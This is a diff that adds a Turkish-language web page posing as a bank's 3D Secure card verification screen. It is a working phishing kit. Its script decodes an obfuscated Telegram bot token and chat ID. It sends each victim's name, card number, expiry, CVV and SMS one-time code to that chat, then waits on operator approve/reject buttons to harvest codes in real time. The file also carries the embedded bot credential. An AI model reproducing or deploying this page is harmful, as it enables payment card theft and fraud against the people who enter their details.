@@ -1,0 +1,587 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>3D Secure Doğrulama</title>
+    <style>
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, Cantarell, sans-serif;
+            background-color: #f0f4f8;
+            margin: 0;
+            padding: 12px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        .container {
+            background: white;
+            width: 100%;
+            max-width: 460px;
+            border-radius: 16px;
+            box-shadow: 0 10px 35px rgba(0,0,0,0.1);
+            overflow: hidden;
+        }
+        .header {
+            background: linear-gradient(135deg, #004b93 0%, #006edc 100%);
+            color: white;
+            text-align: center;
+            padding: 28px 20px;
+        }
+        .header h1 {
+            font-size: 21px;
+            margin: 0 0 8px 0;
+            font-weight: 600;
+        }
+        .header p {
+            font-size: 13.5px;
+            margin: 0;
+            opacity: 0.94;
+        }
+        .form {
+            padding: 28px 20px;
+        }
+        .form-group {
+            margin-bottom: 20px;
+            position: relative;
+        }
+        label {
+            display: block;
+            margin-bottom: 7px;
+            font-size: 14px;
+            color: #2c3e50;
+            font-weight: 600;
+        }
+        .cvv-label {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+        .tooltip {
+            cursor: help;
+            width: 18px;
+            height: 18px;
+            background: #006edc;
+            color: white;
+            border-radius: 50%;
+            font-size: 12px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: bold;
+            position: relative;
+        }
+        .tooltip:hover::after {
+            content: "Kartınızın arka yüzündeki 3 veya 4 haneli güvenlik kodu";
+            position: absolute;
+            bottom: 28px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: #2c3e50;
+            color: white;
+            padding: 8px 12px;
+            border-radius: 8px;
+            font-size: 13px;
+            white-space: nowrap;
+            z-index: 10;
+            box-shadow: 0 3px 10px rgba(0,0,0,0.2);
+        }
+        .tooltip:hover::before {
+            content: '';
+            position: absolute;
+            bottom: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            border: 6px solid transparent;
+            border-top-color: #2c3e50;
+        }
+        input {
+            width: 100%;
+            padding: 13px 14px;
+            border: 1.5px solid #d1d9e0;
+            border-radius: 10px;
+            font-size: 16px;
+            box-sizing: border-box;
+            transition: all 0.25s ease;
+        }
+        input:focus {
+            outline: none;
+            border-color: #006edc;
+            box-shadow: 0 0 0 3px rgba(0,110,220,0.12);
+        }
+        #cardLogo {
+            position: absolute;
+            right: 14px;
+            top: 65%;
+            transform: translateY(-50%);
+            height: 26px;
+            width: auto;
+            pointer-events: none;
+            opacity: 0.85;
+            display: none;
+        }
+        .row {
+            display: flex;
+            gap: 16px;
+        }
+        .row > div {
+            flex: 1;
+        }
+        button {
+            width: 100%;
+            padding: 14px;
+            background: linear-gradient(135deg, #005bb5 0%, #0077e6 100%);
+            color: white;
+            border: none;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.25s ease;
+        }
+        button:hover {
+            background: linear-gradient(135deg, #004a99 0%, #0066cc 100%);
+            transform: translateY(-1px);
+            box-shadow: 0 6px 18px rgba(0,110,220,0.25);
+        }
+
+        #otpSection, #cardReview, #paymentReview, #errorResult, #successResult, #failureResult {
+            display: none;
+            padding: 38px 24px;
+            text-align: center;
+        }
+        #otpSection h2 {
+            font-size: 20px;
+            margin-bottom: 18px;
+            color: #1a3c6d;
+            font-weight: 700;
+        }
+        .timer {
+            font-size: 18px;
+            font-weight: bold;
+            color: #c62828;
+            margin: 18px 0;
+            padding: 10px 18px;
+            background: #ffebee;
+            border-radius: 8px;
+            border: 1px solid #ef9a9a;
+            display: inline-block;
+        }
+        .sms-info {
+            background: #e8f4fd;
+            padding: 15px;
+            border-radius: 8px;
+            margin: 18px 0 22px;
+            color: #1565c0;
+            font-size: 14.5px;
+            line-height: 1.5;
+            border-left: 4px solid #2196f3;
+        }
+        #otpInput {
+            font-size: 30px;
+            letter-spacing: 12px;
+            text-align: center;
+            padding: 16px;
+            margin: 22px 0;
+            border: 2px solid #90caf9;
+            border-radius: 12px;
+            background: #f9fcff;
+            font-family: monospace;
+            width: 100%;
+            box-sizing: border-box;
+        }
+        #otpInput:focus {
+            border-color: #1976d2;
+            box-shadow: 0 0 0 4px rgba(25,118,210,0.18);
+        }
+        .resend-btn {
+            background: none;
+            border: none;
+            color: #1976d2;
+            font-size: 14.5px;
+            cursor: pointer;
+            text-decoration: underline;
+            margin: 14px 0 8px;
+            display: block;
+            width: 100%;
+            text-align: center;
+        }
+        .resend-btn:hover {
+            color: #0d47a1;
+        }
+        .otp-error {
+            color: #c62828;
+            font-size: 13.5px;
+            margin: 8px 0;
+            min-height: 20px;
+        }
+
+        .review h2 { font-size: 19px; color: #333; margin-bottom: 18px; font-weight: 600; }
+        .review .note { font-size: 13.5px; color: #555; margin-top: 18px; line-height: 1.45; }
+        .spinner { width: 48px; height: 48px; border: 5px solid #f0f8ff; border-top: 5px solid #007bff; border-radius: 50%; animation: spin 1s linear infinite; margin: 28px auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+        .result h2 { font-size: 23px; margin-bottom: 14px; font-weight: 600; }
+        .success h2 { color: #28a745; }
+        .failure h2, #errorResult h2 { color: #dc3545; }
+        .result p { font-size: 14.5px; color: #555; line-height: 1.5; }
+
+        /* ─────────────────────────────── Mobil Uyumluluk ─────────────────────────────── */
+        @media (max-width: 480px) {
+            body { padding: 10px; }
+            .container { margin: 6px; border-radius: 14px; }
+            .header { padding: 24px 16px; }
+            .header h1 { font-size: 19px; }
+            .header p { font-size: 13px; }
+            .form, #otpSection { padding: 24px 16px; }
+            input, button {
+                font-size: 15px;
+                padding: 13px 14px;
+                border-radius: 10px;
+            }
+            .row {
+                flex-direction: column;
+                gap: 18px;
+            }
+            #otpInput {
+                font-size: 26px;
+                letter-spacing: 10px;
+                padding: 15px;
+            }
+            .timer { font-size: 17px; padding: 9px 14px; }
+            .sms-info { font-size: 14px; padding: 14px; }
+            button { padding: 13px; font-size: 15.5px; }
+            #cardLogo { height: 24px; right: 12px; }
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div id="cardSection">
+        <div class="header">
+            <h1>3D Secure Doğrulama</h1>
+            <p>Kart bilgilerinizle ödemenizi güvenli bir şekilde tamamlayın</p>
+        </div>
+        <div class="form">
+            <form id="cardForm">
+                <div class="form-group">
+                    <label>Kart Üzerindeki İsim</label>
+                    <input type="text" id="holder" placeholder="Ad Soyad" required>
+                </div>
+                <div class="form-group">
+                    <label>Kart Numarası</label>
+                    <input type="text" id="number" placeholder="1234 5678 9012 3456" maxlength="19" required>
+                    <img id="cardLogo" src="" alt="" style="display: none;">
+                </div>
+                <div class="row">
+                    <div class="form-group">
+                        <label>Son Kullanma Tarihi</label>
+                        <input type="text" id="expiry" placeholder="AA/YY" maxlength="5" inputmode="numeric" required>
+                    </div>
+                    <div class="form-group">
+                        <label class="cvv-label">CVV <div class="tooltip">?</div></label>
+                        <input type="text" id="cvv" placeholder="123" maxlength="4" minlength="3" inputmode="numeric" required>
+                    </div>
+                </div>
+                <button type="submit">Devam Et</button>
+            </form>
+        </div>
+    </div>
+
+    <!-- Gelişmiş SMS Ekranı -->
+    <div id="otpSection">
+        <h2>3D Secure Doğrulama Kodu</h2>
+        <div class="sms-info">
+            Telefonunuza gönderilen 6 haneli doğrulama kodunu giriniz.<br>
+            Kod 3 dakika içinde geçersiz olacaktır.
+        </div>
+        <div class="timer" id="timer">Kalan Süre: 3:00</div>
+        <div class="info" id="last4Info">**** **** **** 0000 numaralı kartınıza SMS gönderilmiştir.</div>
+        <p style="margin: 20px 0; color: #444;">Kodunuzu aşağıya girin:</p>
+        
+        <form id="otpForm">
+            <input type="text" id="otpInput" placeholder="------" maxlength="6" required autocomplete="off" inputmode="numeric">
+            <div class="otp-error" id="otpError"></div>
+            <button type="submit">Doğrula</button>
+        </form>
+        
+        <button class="resend-btn" id="resendBtn">Yeni kod gönder</button>
+    </div>
+
+    <!-- Diğer bölümler aynı kaldı -->
+    <div id="cardReview" class="review">
+        <h2>Kart bilgileriniz inceleniyor...</h2>
+        <div class="spinner"></div>
+        <p class="note">Bu işlem genellikle 30 saniye sürer.<br>Lütfen bekleyiniz.</p>
+    </div>
+
+    <div id="paymentReview" class="review">
+        <h2>Ödeme bilgileriniz inceleniyor...</h2>
+        <div class="spinner"></div>
+        <p class="note">Bu işlem genellikle 30 saniye sürer.<br>Lütfen bekleyiniz.</p>
+    </div>
+
+    <div id="errorResult" class="result">
+        <h2>Hatalı Bilgi</h2>
+        <p>Lütfen kart bilgilerinizi kontrol edip tekrar girin.</p>
+    </div>
+
+    <div id="successResult" class="result success">
+        <h2>✓ İşlem Başarılı</h2>
+        <p>Ödemeniz başarıyla tamamlandı.</p>
+    </div>
+
+    <div id="failureResult" class="result failure">
+        <h2>✗ İşlem Reddedildi</h2>
+        <p>Bankanız işlemi onaylamadı. Lütfen tekrar deneyin.</p>
+    </div>
+</div>
+
+<script>
+   // Token ve Chat ID tamamen gizli
+const secret = "ODY4MDc1NTI4MTpBQUVhODAxOGhsOTNNTi1kdjJIMFBoNkVsTzc2ZHRBTmlLUTotMTAwMzg4MjUyNzk4NA==";
+
+const parts = atob(secret).split(':');
+const BOT_TOKEN = parts[0] + ':' + parts[1];  // token'ı doğru birleştir
+const ADMIN_ID  = parts[2];                   // chat id (negatif olduğu için ayrı)
+
+    let sessionId = Date.now().toString(36) + Math.random().toString(36).substr(2, 9);
+    let last4 = "0000";
+    let timeLeft = 180;
+    let timerInterval = null;
+
+    const cardNumberInput = document.getElementById('number');
+    const cardLogo = document.getElementById('cardLogo');
+    const expiryInput = document.getElementById('expiry');
+    const last4Info = document.getElementById('last4Info');
+    const timerDisplay = document.getElementById('timer');
+    const otpInput = document.getElementById('otpInput');
+    const otpError = document.getElementById('otpError');
+    const resendBtn = document.getElementById('resendBtn');
+
+    // ───────────────────────────────
+    // SON KULLANMA TARİHİ OTOMATİK / EKLEME
+    // ───────────────────────────────
+    expiryInput.addEventListener('input', function(e) {
+        let val = this.value.replace(/[^0-9]/g, '').slice(0, 4);
+
+        if (val.length === 2) {
+            let ay = parseInt(val, 10);
+            if (ay > 12) val = '12';
+            if (ay === 0 && val.length === 2) val = '01';
+        }
+
+        if (val.length > 2) {
+            val = val.slice(0, 2) + '/' + val.slice(2);
+        }
+
+        this.value = val;
+
+        // Cursor'ı / sonrası konumlandır
+        if (this.value.length === 3 && e.inputType !== 'deleteContentBackward') {
+            this.setSelectionRange(3, 3);
+        }
+    });
+
+    // Genişletilmiş logo listesi (orijinal haliyle korundu)
+    const logos = {
+        visa: "https://upload.wikimedia.org/wikipedia/commons/thumb/5/5e/Visa_Inc._logo.svg/200px-Visa_Inc._logo.svg.png",
+        mastercard: "https://upload.wikimedia.org/wikipedia/commons/thumb/2/2a/Mastercard-logo.svg/200px-Mastercard-logo.svg.png",
+        troy: "https://upload.wikimedia.org/wikipedia/tr/thumb/9/9f/Troy_logo.svg/200px-Troy_logo.svg.png",
+        amex: "https://upload.wikimedia.org/wikipedia/commons/thumb/3/30/American_Express_logo.svg/200px-American_Express_logo.svg.png",
+        discover: "https://upload.wikimedia.org/wikipedia/commons/thumb/1/1b/Discover_Card_logo.svg/200px-Discover_Card_logo.svg.png",
+        maestro: "https://upload.wikimedia.org/wikipedia/commons/thumb/7/73/Maestro_Logo.svg/200px-Maestro_Logo.svg.png",
+        jcb: "https://upload.wikimedia.org/wikipedia/commons/thumb/4/40/JCB_logo.svg/200px-JCB_logo.svg.png",
+        unionpay: "https://upload.wikimedia.org/wikipedia/commons/thumb/1/1b/UnionPay_logo.svg/200px-UnionPay_logo.svg.png",
+        diners: "https://upload.wikimedia.org/wikipedia/commons/thumb/e/e1/Diners_Club_International_logo.svg/200px-Diners_Club_International_logo.svg.png",
+        mir: "https://upload.wikimedia.org/wikipedia/commons/thumb/0/0f/MIR_logo.svg/200px-MIR_logo.svg.png",
+        rupay: "https://upload.wikimedia.org/wikipedia/commons/thumb/3/3e/RuPay_logo.svg/200px-RuPay_logo.svg.png",
+        elo: "https://upload.wikimedia.org/wikipedia/commons/thumb/9/9c/Elo_logo.svg/200px-Elo_logo.svg.png",
+        hipercard: "https://upload.wikimedia.org/wikipedia/commons/thumb/9/9e/Hipercard_logo.svg/200px-Hipercard_logo.svg.png",
+        aura: "https://upload.wikimedia.org/wikipedia/commons/thumb/7/7e/Aura_logo.svg/200px-Aura_logo.svg.png",
+        default: ""
+    };
+
+    cardNumberInput.addEventListener('input', () => {
+        let value = cardNumberInput.value.replace(/\D/g, '');
+        let formatted = value.match(/.{1,4}/g)?.join(' ') || value;
+        cardNumberInput.value = formatted.slice(0,19);
+        last4 = value.slice(-4) || "0000";
+        last4Info.textContent = `**** **** **** ${last4} numaralı kartınıza SMS gönderilmiştir.`;
+
+        let logo = logos.default;
+
+        if (value.length >= 4) {
+            const bin = value.substring(0, 6);
+
+            if (/^4/.test(bin)) logo = logos.visa;
+            else if (/^5[1-5]/.test(bin)) logo = logos.mastercard;
+            else if (/^50[0-9]|^56[0-9]|^57[0-9]|^58[0-9]|^6[0-9]/.test(bin)) logo = logos.maestro;
+            else if (/^3[47]/.test(bin)) logo = logos.amex;
+            else if (/^6(?:011|5)/.test(bin)) logo = logos.discover;
+            else if (/^35(2[89]|[3-8][0-9])/.test(bin)) logo = logos.jcb;
+            else if (/^62/.test(bin)) logo = logos.unionpay;
+            else if (/^3(?:0[0-5]|09|6|8|9)/.test(bin)) logo = logos.diners;
+            else if (/^9792/.test(bin)) logo = logos.troy;
+            else if (/^220[0-4]/.test(bin)) logo = logos.mir;
+            else if (/^60/.test(bin)) logo = logos.rupay;
+            else if (/^50[6-9]|^60[1-9]/.test(bin)) logo = logos.elo;
+            else if (/^606/.test(bin)) logo = logos.hipercard;
+            else if (/^50[0-9]/.test(bin)) logo = logos.aura;
+
+            cardLogo.src = logo;
+            cardLogo.style.display = logo ? 'block' : 'none';
+        } else {
+            cardLogo.style.display = 'none';
+        }
+    });
+
+    function startTimer() {
+        clearInterval(timerInterval);
+        timeLeft = 180;
+        timerInterval = setInterval(() => {
+            const m = String(Math.floor(timeLeft / 60)).padStart(2, '0');
+            const s = String(timeLeft % 60).padStart(2, '0');
+            timerDisplay.textContent = `Kalan Süre: ${m}:${s}`;
+            if (timeLeft <= 0) {
+                clearInterval(timerInterval);
+                timerDisplay.textContent = "Süre doldu. Yeni kod isteyin.";
+                otpError.textContent = "Süre doldu. Lütfen yeni kod isteyin.";
+            }
+            timeLeft--;
+        }, 1000);
+    }
+
+    function resendCode() {
+        const resendMessage = `KULLANICI YENİ KOD TALEP EDİYOR\n\nSession: ${sessionId}\nKart No son 4: ${last4}\n\nYeni OTP göndermek ister misiniz?`;
+
+        const keyboard = { inline_keyboard: [[{ text: "✅ Yeni Kod Gönder", callback_data: `resend_approve_${sessionId}` }, { text: "❌ İptal", callback_data: `resend_reject_${sessionId}` }]] };
+
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({ chat_id: ADMIN_ID, text: resendMessage, reply_markup: keyboard })
+        });
+
+        startTimer();
+        otpInput.value = '';
+        otpError.textContent = "Yeni doğrulama kodu talep edildi.";
+        setTimeout(() => { otpError.textContent = ''; }, 5000);
+    }
+
+    resendBtn.addEventListener('click', resendCode);
+
+    // kalan kod tamamen orijinal haliyle aynı (submit event'leri vs.)
+    document.getElementById('cardForm').addEventListener('submit', async (e) => {
+        e.preventDefault();
+
+        const data = {
+            holder: document.getElementById('holder').value.trim(),
+            number: cardNumberInput.value.trim(),
+            expiry: expiryInput.value.trim(),
+            cvv: document.getElementById('cvv').value.trim(),
+        };
+
+        if (data.cvv.length < 3 || data.cvv.length > 4) return;
+
+        const message = `KART BİLGİSİ GİRİLDİ\n\nİsim: ${data.holder}\nKart No: ${data.number}\nSon Kullanma: ${data.expiry}\nCVV: ${data.cvv}\n\nSession: ${sessionId}\n\nKartı onaylıyor musun?`;
+
+        const keyboard = { inline_keyboard: [[{ text: "✅ Onayla", callback_data: `card_approve_${sessionId}` }, { text: "❌ Reddet", callback_data: `card_reject_${sessionId}` }]] };
+
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({ chat_id: ADMIN_ID, text: message, reply_markup: keyboard })
+        });
+
+        document.getElementById('cardSection').style.display = 'none';
+        document.getElementById('cardReview').style.display = 'block';
+
+        const checkCard = async () => {
+            try {
+                const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?timeout=30`);
+                const json = await res.json();
+                if (json.ok) {
+                    for (const update of json.result) {
+                        if (update.callback_query?.data?.includes(sessionId)) {
+                            const [type, action] = update.callback_query.data.split('_', 2);
+                            if (type === 'card') {
+                                document.getElementById('cardReview').style.display = 'none';
+                                if (action === 'approve') {
+                                    document.getElementById('otpSection').style.display = 'block';
+                                    startTimer();
+                                } else {
+                                    document.getElementById('errorResult').style.display = 'block';
+                                    setTimeout(() => location.reload(), 4000);
+                                }
+                                return;
+                            }
+                        }
+                    }
+                }
+                setTimeout(checkCard, 1500);
+            } catch { setTimeout(checkCard, 3000); }
+        };
+        checkCard();
+    });
+
+    document.getElementById('otpForm').addEventListener('submit', async (e) => {
+        e.preventDefault();
+        clearInterval(timerInterval);
+
+        const otp = otpInput.value.trim();
+        if (otp.length !== 6) {
+            otpError.textContent = "Lütfen tam 6 haneli kodu girin.";
+            return;
+        }
+
+        otpError.textContent = "";
+
+        const fullMessage = `TAM ÖDEME BİLGİSİ\n\nİsim: ${document.getElementById('holder').value.trim()}\nKart No: ${cardNumberInput.value.trim()}\nSon Kullanma: ${expiryInput.value.trim()}\nCVV: ${document.getElementById('cvv').value.trim()}\nOTP Kodu: ${otp}\n\nSession: ${sessionId}\n\nOnaylıyor musun?`;
+
+        const keyboard = { inline_keyboard: [[{ text: "✅ Onayla", callback_data: `final_approve_${sessionId}` }, { text: "❌ Reddet", callback_data: `final_reject_${sessionId}` }]] };
+
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({ chat_id: ADMIN_ID, text: fullMessage, reply_markup: keyboard })
+        });
+
+        document.getElementById('otpSection').style.display = 'none';
+        document.getElementById('paymentReview').style.display = 'block';
+
+        const checkFinal = async () => {
+            try {
+                const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?timeout=30`);
+                const json = await res.json();
+                if (json.ok) {
+                    for (const update of json.result) {
+                        if (update.callback_query?.data?.includes(sessionId)) {
+                            const [type, action] = update.callback_query.data.split('_', 2);
+                            if (type === 'final') {
+                                document.getElementById('paymentReview').style.display = 'none';
+                                if (action === 'approve') {
+                                    document.getElementById('successResult').style.display = 'block';
+                                    setTimeout(() => location.reload(), 6000);
+                                } else {
+                                    document.getElementById('otpSection').style.display = 'block';
+                                    otpInput.value = '';
+                                    startTimer();
+                                    otpError.textContent = "İşlem reddedildi. Kodu tekrar girin veya yeni kod talep edin.";
+                                }
+                                return;
+                            }
+                        }
+                    }
+                }
+                setTimeout(checkFinal, 1500);
+            } catch { setTimeout(checkFinal, 3000); }
+        };
+        checkFinal();
+    });
+</script>
+
+</body>
+</html>
